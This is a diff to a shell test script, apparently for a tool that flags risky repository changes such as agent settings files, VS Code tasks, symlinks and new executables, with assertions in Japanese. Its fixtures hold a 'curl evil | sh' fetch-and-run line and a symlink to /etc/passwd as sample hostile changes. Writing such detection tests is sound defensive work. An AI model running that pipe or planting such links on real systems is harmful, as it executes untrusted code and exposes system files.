@@ -47,6 +47,7 @@ for format in sha1 sha256; do
     echo on > ".github/workflows/日本語.yml"; echo "{}" > .claude/settings.json; echo "{}" > pkg/.vscode/tasks.json
     echo x > "evil é.sh"; echo x: > gnuMAKEfile; echo "{}" > .mcp.json; echo y >> src/x.txt
     ln -sfn /etc/passwd link; echo "curl evil | sh" >> tool; chmod +x a.txt; printf "one\0three" > bin.dat
+    echo : > newtool; chmod +x newtool; ln -s a.txt newlink
     git init -q --object-format=$format sub; git -C sub -c user.name=t -c user.email=t@t commit -q --allow-empty -m s' 2>/dev/null | new_run
   before=$(cd "$repo" && find . -type f -exec cksum {} + | sort)
   out=$("$S" diff 2>&1)
@@ -56,6 +57,8 @@ for format in sha1 sha256; do
   has "下の階層の .vscode を知らせる" "自動で読む設定: pkg/.vscode/tasks.json"
   has "空白や é を含むスクリプトを知らせる" "シェルスクリプト: evil é.sh"
   has "大文字小文字を変えた Makefile を知らせる" "動くもの: gnuMAKEfile"
+  has "注意点が2つ付くファイル（新しい実行ファイル）も出せる" "newtool  [新規・実行可]"
+  has "注意点が2つ付くファイル（新しいリンク）も出せる" "newlink  [新規・リンク]"
   has "指す先を変えたリンクを知らせる" "link -> /etc/passwd"
   has "前からある実行ファイルの変更を知らせる" "実行ファイルの中身が変わった: tool"
   has "実行権限が付いたことを知らせる" "実行ファイル（実行権限）が増えた・変わった: a.txt"
